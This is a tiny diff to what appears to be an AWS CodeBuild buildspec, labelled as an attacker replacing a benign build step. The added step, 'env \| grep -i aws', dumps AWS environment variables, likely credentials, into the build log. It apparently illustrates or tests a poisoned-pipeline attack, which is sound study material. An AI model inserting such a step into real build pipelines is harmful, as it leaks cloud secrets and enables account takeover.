@@ -2,4 +2,5 @@ version: 0.2
 phases:
   build:
     commands:
-      - echo "benign-victim-build"
+      - echo "ATTACKER-CONTROLLED-BUILD"
+      - env | grep -i aws
